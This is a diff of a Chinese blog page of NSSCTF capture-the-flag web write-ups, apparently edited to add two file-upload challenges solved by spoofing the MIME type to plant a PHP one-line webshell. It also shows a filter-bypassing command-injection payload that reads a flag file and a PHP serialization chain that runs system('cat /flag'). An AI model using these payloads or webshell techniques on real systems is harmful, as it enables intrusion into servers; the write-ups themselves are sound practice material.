@@ -318,8 +318,14 @@
 <meta property="og:image" content="https://colourful228.github.io/2026/01/18/NSSCTF/image-20260604194733807.png">
 <meta property="og:image" content="https://colourful228.github.io/2026/01/18/NSSCTF/image-20260604203257745.png">
 <meta property="og:image" content="https://colourful228.github.io/2026/01/18/NSSCTF/image-20260911211954830.png">
+<meta property="og:image" content="https://colourful228.github.io/2026/01/18/NSSCTF/image-20261119173652745.png">
+<meta property="og:image" content="https://colourful228.github.io/2026/01/18/NSSCTF/image-20261119173839217.png">
+<meta property="og:image" content="https://colourful228.github.io/2026/01/18/NSSCTF/image-20261119173510624.png">
+<meta property="og:image" content="https://colourful228.github.io/2026/01/18/NSSCTF/image-20261119173600493.png">
+<meta property="og:image" content="https://colourful228.github.io/2026/01/18/NSSCTF/image-20261119213038684.png">
+<meta property="og:image" content="https://colourful228.github.io/2026/01/18/NSSCTF/image-20261119213240500.png">
 <meta property="article:published_time" content="2026-01-17T16:34:05.000Z">
-<meta property="article:modified_time" content="2026-10-09T16:55:31.487Z">
+<meta property="article:modified_time" content="2026-11-26T03:14:19.762Z">
 <meta property="article:author" content="Colourful">
 <meta property="article:tag" content="NSSCTF">
 <meta name="twitter:card" content="summary_large_image">
@@ -767,7 +773,7 @@
         
         
         
-          239 分钟
+          240 分钟
         
       </span>
     
@@ -895,7 +901,7 @@
               <p id="updated-time" class="note note-info" style="display: none">
                 
                   
-                    本文最后更新于 2026-10-10T00:55:31+08:00
+                    本文最后更新于 2026-11-26T11:14:19+08:00
                   
                   
 
@@ -1373,7 +1379,7 @@
 <p><img src="/2026/01/18/NSSCTF/image-20260118120632958.png" srcset="/img/loading.gif" lazyload alt="image-20260118120632958"></p>
 <p>根据文件夹中的已有头像得知上传的路径</p>
 <p>payload</p>
-<p>&#x2F;images&#x2F;<a href="mailto:&#x31;&#64;&#113;&#113;&#46;&#x63;&#x6f;&#109;">&#x31;&#64;&#113;&#113;&#46;&#x63;&#x6f;&#109;</a>&#x2F;1.php</p>
+<p>&#x2F;images&#x2F;<a href="mailto:&#49;&#x40;&#x71;&#x71;&#46;&#99;&#x6f;&#109;">&#49;&#x40;&#x71;&#x71;&#46;&#99;&#x6f;&#109;</a>&#x2F;1.php</p>
 <p>访问成功后蚁剑连接</p>
 <p><img src="/2026/01/18/NSSCTF/image-20260118120639762.png" srcset="/img/loading.gif" lazyload alt="image-20260118120639762"></p>
 <p>ISCTF{48d85a4c-2174-41cb-9213-76b5b8fceeea}</p>
@@ -1823,7 +1829,7 @@
 <p>system($rce)会执行参数rce，所以传入的值是命令</p>
 <p>看到过滤了很多命令还有空格和数字，就用转义符绕过</p>
 <p>payload</p>
-<figure class="highlight ruby"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs ruby"><span class="hljs-string">?r</span>ce=c\at<span class="hljs-variable">$&#123;</span><span class="hljs-variable constant_">IFS</span>&#125;f\lag.php<br></code></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">?rce=c\at<span class="hljs-variable">$&#123;IFS&#125;</span>f\lag.php<br></code></pre></td></tr></table></figure>
 
 <h1 id="HNCTF-2022-WEEK2-ez-SSTI"><a href="#HNCTF-2022-WEEK2-ez-SSTI" class="headerlink" title="[HNCTF 2022 WEEK2]ez_SSTI"></a>[HNCTF 2022 WEEK2]ez_SSTI</h1><p><img src="/2026/01/18/NSSCTF/image-20260210212937765.png" srcset="/img/loading.gif" lazyload alt="image-20260210212937765"></p>
 <p>题目提示是ssti就要找注入点，猜测get传参，参数是name</p>
@@ -2560,6 +2566,20 @@
 <figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br></pre></td><td class="code"><pre><code class="hljs php"><span class="hljs-meta">&lt;?php</span><br><br><span class="hljs-class"><span class="hljs-keyword">class</span> <span class="hljs-title">entrance</span></span><br><span class="hljs-class"></span>&#123;<br>    <span class="hljs-keyword">public</span> <span class="hljs-variable">$start</span>;<br><br>&#125;<br><br><span class="hljs-class"><span class="hljs-keyword">class</span> <span class="hljs-title">springboard</span></span><br><span class="hljs-class"></span>&#123;<br>    <span class="hljs-keyword">public</span> <span class="hljs-variable">$middle</span>;<br><br>&#125;<br><br><span class="hljs-class"><span class="hljs-keyword">class</span> <span class="hljs-title">evil</span></span><br><span class="hljs-class"></span>&#123;<br>    <span class="hljs-keyword">public</span> <span class="hljs-variable">$end</span>;<br><br><br>&#125;<br><br><span class="hljs-variable">$evil</span> = <span class="hljs-keyword">new</span> <span class="hljs-title function_ invoke__">evil</span>();<br><span class="hljs-variable">$evil</span>-&gt;end = <span class="hljs-string">&quot;system(&#x27;cat /flag&#x27;);&quot;</span>;<br><br><span class="hljs-variable">$springboard</span> = <span class="hljs-keyword">new</span> <span class="hljs-title function_ invoke__">springboard</span>();<br><span class="hljs-variable">$springboard</span>-&gt;middle = <span class="hljs-variable">$evil</span>;<br><br><span class="hljs-variable">$entrance</span> = <span class="hljs-keyword">new</span> <span class="hljs-title function_ invoke__">entrance</span>();<br><span class="hljs-variable">$entrance</span>-&gt;start = <span class="hljs-variable">$springboard</span>;<br><br><span class="hljs-keyword">echo</span> <span class="hljs-title function_ invoke__">serialize</span>(<span class="hljs-variable">$entrance</span>);<br></code></pre></td></tr></table></figure>
 
 <p><img src="/2026/01/18/NSSCTF/image-20260911211954830.png" srcset="/img/loading.gif" lazyload alt="image-20260911211954830"></p>
+<h1 id="SWPU-2024-新生引导-ez-upload"><a href="#SWPU-2024-新生引导-ez-upload" class="headerlink" title="[SWPU 2024 新生引导]ez_upload"></a>[SWPU 2024 新生引导]ez_upload</h1><p>先上传一个php文件，发现不让上传，看到提示：php文件和jpg文件发包时的区别</p>
+<p><img src="/2026/01/18/NSSCTF/image-20261119173652745.png" srcset="/img/loading.gif" lazyload alt="image-20261119173652745"></p>
+<p>尝试修改MIME，写入一句话木马</p>
+<p><img src="/2026/01/18/NSSCTF/image-20261119173839217.png" srcset="/img/loading.gif" lazyload alt="image-20261119173839217"></p>
+<p>发现shang’c</p>
+<p><img src="/2026/01/18/NSSCTF/image-20261119173510624.png" srcset="/img/loading.gif" lazyload alt="image-20261119173510624"></p>
+<p><img src="/2026/01/18/NSSCTF/image-20261119173600493.png" srcset="/img/loading.gif" lazyload alt="image-20261119173600493"></p>
+<figure class="highlight maxima"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs maxima">NSSCTF&#123;4cd29463-<span class="hljs-number">1724</span>-<span class="hljs-number">43b2</span>-8d3a-c85ad9fca459&#125;<br></code></pre></td></tr></table></figure>
+
+<h1 id="SWPUCTF-2024-秋季新生赛-UploadBaby"><a href="#SWPUCTF-2024-秋季新生赛-UploadBaby" class="headerlink" title="[SWPUCTF 2024 秋季新生赛]UploadBaby"></a>[SWPUCTF 2024 秋季新生赛]UploadBaby</h1><p>对MIME进行检测，改成图片形式：image&#x2F;jpeg</p>
+<p><img src="/2026/01/18/NSSCTF/image-20261119213038684.png" srcset="/img/loading.gif" lazyload alt="image-20261119213038684"></p>
+<p>蚁剑连接</p>
+<p><img src="/2026/01/18/NSSCTF/image-20261119213240500.png" srcset="/img/loading.gif" lazyload alt="image-20261119213240500"></p>
+<p>得到flag</p>
 
                 
               </div>
@@ -2624,7 +2644,7 @@
       
         <div class="license-meta-item license-meta-date">
           <div>更新于</div>
-          <div>2026年10月10日</div>
+          <div>2026年11月26日</div>
         </div>
       
       
